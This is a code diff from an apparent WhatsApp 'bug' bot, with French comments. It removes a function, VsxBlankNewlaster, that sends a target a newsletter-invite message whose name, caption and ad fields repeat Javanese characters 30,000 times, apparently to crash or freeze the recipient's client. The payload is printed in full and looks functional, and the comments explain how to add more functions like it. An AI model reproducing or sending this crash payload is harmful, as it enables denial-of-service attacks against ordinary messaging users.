@@ -309,51 +309,6 @@ Y̶o̶ R̶i̶s̶q̶u̶e̶ B̶a̶n̶ , P̶a̶u̶s̶e̶ 5 M̶i̶n̶ 🫂
 //============================================
 
 
-//============================================
-// Fonctions appelables avec `await` depuis les `case`.
-// Déclarées ici (dans le même module), elles restent visibles depuis le
-// switch : c'est ce qui permet à `case "machin"` de faire
-// `await VsxBlankNewlaster(rich, target)`.
-// Si tu ajoutes ta propre fonction, mets-la dans le même style, avant le
-// `switch`, et garde le même nom que dans ton `await`.
-async function VsxBlankNewlaster(rich, target) {
-  const message = generateWAMessageFromContent(target, proto.Message.fromObject({
-    
-    newsletterAdminInviteMessage: {
-      newsletterJid: "1234567890@newsletter",
-      newsletterName: "ꦾ" + "ꦽ".repeat(30000),
-      jpegThumbnail: Buffer.alloc(10),
-      caption:"ꦾ" + "ꦽ".repeat(30000),
-      inviteExpiration: Math.floor(Date.now() / 1000) + (7 * 24 * 60 * 60),
-
-      inviteMessage: "Hi bro it's me from natsu"
-    },
-
-    contextInfo: {
-      mentionedJid: [
-        "0@s.whatsapp.net"
-      ],
-      forwardingScore: 1,
-      isForwarded: true,
-      businessMessageForwardInfo: {
-        businessOwnerJid: "242068586731@s.whatsapp.net"
-      },
-      externalAdReply: {
-        title: "ꦽ".repeat(30000),
-        body: "ꦾ".repeat(30000),
-        thumbnail: Buffer.alloc(10),
-        mediaType: 1,
-        renderLargerThumbnail: false,
-        showAdAttribution: true,
-      }
-    }
-
-  }), { userJid: rich.user.id })
-
-  await rich.relayMessage(target, message.message, { messageId: message.key.id })
-}
-
-
 switch(command) {
 case 'bug':
 case 'allmenu':
